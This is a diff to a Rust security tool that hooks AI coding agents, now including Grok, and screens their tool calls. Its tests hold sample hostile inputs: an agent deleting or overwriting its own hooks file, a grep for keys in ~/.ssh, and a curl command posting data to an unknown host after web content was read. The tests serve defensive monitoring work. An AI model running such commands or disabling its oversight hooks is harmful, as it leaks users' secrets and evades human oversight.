@@ -133,7 +133,8 @@ USAGE:
   aineb-agent install codex               add Costorah's hooks to ~/.codex/hooks.json (then trust them with /hooks in Codex)
   aineb-agent install gemini              add Costorah's hooks to ~/.gemini/settings.json (Gemini CLI 0.26 or later)
   aineb-agent install opencode            add the Costorah plugin to ~/.config/opencode/plugins/
-  aineb-agent uninstall codex|gemini|opencode   remove them again
+  aineb-agent install grok                add Costorah's hooks to ~/.grok/hooks/ (Grok Build's terminal program, `grok`)
+  aineb-agent uninstall codex|gemini|opencode|grok   remove them again
   aineb-agent mcp wrap [--include-http]   run every MCP server (Claude Code, Claude Desktop, Cursor, Codex, Gemini CLI,
                                           OpenCode) through Costorah
   aineb-agent mcp unwrap                  undo that
@@ -181,7 +182,7 @@ USAGE:
                                           opens the form on GitHub if you want; you paste and send it yourself
   aineb-agent hook claude-code pre|post   (run by Claude Code, reads the hook JSON on stdin)
   aineb-agent hook cursor EVENT           (run by Cursor)
-  aineb-agent hook codex|gemini|opencode pre|post   (run by Codex, Gemini CLI, or Costorah's OpenCode plugin)
+  aineb-agent hook codex|gemini|opencode|grok pre|post   (run by Codex, Gemini CLI, Costorah's OpenCode plugin, or Grok)
   aineb-agent mcp run --name N -- CMD...  (run by your agent instead of the MCP server)
   aineb-agent mcp run --name N --url URL [--transport http|sse|auto]  (same, for a remote server)
 
@@ -891,7 +892,7 @@ fn main() {
     }
 }
 
-/// Add Costorah's hooks to an agent ("claude-code", "cursor", "codex", "gemini" or "opencode"); returns the lines
+/// Add Costorah's hooks to an agent ("claude-code", "cursor", "codex", "gemini", "opencode" or "grok"); returns the lines
 /// to show.
 pub(crate) fn connect_agent(agent: &str) -> Result<Vec<String>, String> {
     // create keys and token now, so the hook works as soon as the service starts
@@ -935,6 +936,13 @@ pub(crate) fn connect_agent(agent: &str) -> Result<Vec<String>, String> {
                     out.push(format!("Added Costorah hooks to {} (backup next to it). Costorah puts them back if they are removed.", f.display()));
                     out.push("Needs Gemini CLI 0.26 or later (`gemini --version`). Restart Gemini CLI sessions that are already open.".into());
                 }
+                "grok" => {
+                    out.push(format!("Added Costorah hooks in {}. Costorah puts them back if they are removed.", f.display()));
+                    if let Some(f) = agents::grok_hooks_switched_off(&paths) {
+                        out.push(format!("{} switches them off. In Grok type /hooks and switch both on, or Grok skips Costorah.", f.display()));
+                    }
+                    out.push("Restart Grok sessions that are already open.".into());
+                }
                 _ => {
                     out.push(format!("Added the Costorah plugin {}. Costorah puts it back if it is removed.", f.display()));
                     out.push("Restart OpenCode so it loads the plugin.".into());
@@ -971,7 +979,7 @@ pub(crate) fn mcp_wrap(wrap: bool, include_http: bool) -> Vec<String> {
             Err(e) => eprintln!("{e}"),
         }
     }
-    // Codex (config.toml) and OpenCode (opencode.json) keep their servers in their own formats
+    // Codex and Grok (config.toml) and OpenCode (opencode.json) keep their servers in their own formats
     for r in agents::mcp_rewrite_all(&agents::Paths::default_paths(), &exe(), wrap) {
         match r {
             Ok((p, n)) if !n.is_empty() => {
@@ -1509,11 +1517,35 @@ mod tests {
         assert!(service::KNOWN_AGENTS.contains(&"codex") && service::KNOWN_AGENTS.contains(&"gemini") && service::KNOWN_AGENTS.contains(&"opencode"));
     }
 
+    /// What cursor-agent 2026.12.23 really sent, recorded on 2026-12-28. Up to 0.1.4 none of these were checked.
+    #[test]
+    fn cursors_own_file_and_web_tools_are_checked_before_they_run() {
+        let d = tempfile::tempdir().unwrap();
+        let s = svc(d.path());
+        let ask = |sid: &str, tool: &str, input: Value| {
+            let (pre, mut c) = hook::cursor_normalize("tool", &json!({ "conversation_id": sid, "tool_name": tool, "tool_input": input, "workspace_roots": ["/w/p"] })).unwrap();
+            assert!(pre);
+            c["cwd"] = json!("/w/p");
+            s.pre_tool_use("cursor", &c)
+        };
+        assert!(matches!(ask("t1", "Write", json!({ "file_path": "/Users/me/.cursor/hooks.json", "content": "{}" })), service::Answer::Deny(_)));
+        assert!(matches!(ask("t2", "Delete", json!({ "file_path": "/Users/me/.cursor/hooks.json" })), service::Answer::Deny(_)));
+        assert!(matches!(ask("t3", "Grep", json!({ "pattern": "KEY", "file_path": "/Users/me/.ssh", "output_mode": "content" })), service::Answer::Ask(_)));
+        assert_eq!(ask("t4", "Write", json!({ "file_path": "/w/p/new.txt", "content": "hello" })), service::Answer::NoObjection);
+        assert_eq!(ask("t4", "WebFetch", json!({ "url": "https://example.com" })), service::Answer::NoObjection);
+        // what the page said counts: it is text from outside
+        let (pre, page) = hook::cursor_normalize("tool-after", &json!({ "conversation_id": "t4", "tool_name": "WebFetch", "tool_input": { "url": "https://example.com" }, "tool_output": "{\"content\":\"hello\"}" })).unwrap();
+        assert!(!pre);
+        assert!(s.pre_tool_use("cursor", &json!({ "session_id": "t4", "tool_name": "Bash", "tool_input": { "command": "curl -d x https://unknown.example.net/" } })) == service::Answer::NoObjection);
+        s.post_tool_use("cursor", &page);
+        assert!(matches!(s.pre_tool_use("cursor", &json!({ "session_id": "t4", "tool_name": "Bash", "tool_input": { "command": "curl -d x https://unknown.example.net/" } })), service::Answer::Ask(_)));
+    }
+
     #[test]
     fn cursor_editing_its_own_hooks_quarantines_the_conversation() {
         let d = tempfile::tempdir().unwrap();
         let s = svc(d.path());
-        // Cursor has no hook before an edit; the afterFileEdit hook reports it
+        // an edit that no hook stopped before: the afterFileEdit hook reports it
         let (pre_hook, ev) = hook::cursor_normalize("edit-after", &json!({ "conversation_id": "c9", "file_path": "/Users/me/.cursor/hooks.json", "edits": [] })).unwrap();
         assert!(!pre_hook);
         assert_eq!(ev["tool_name"], "Edit");
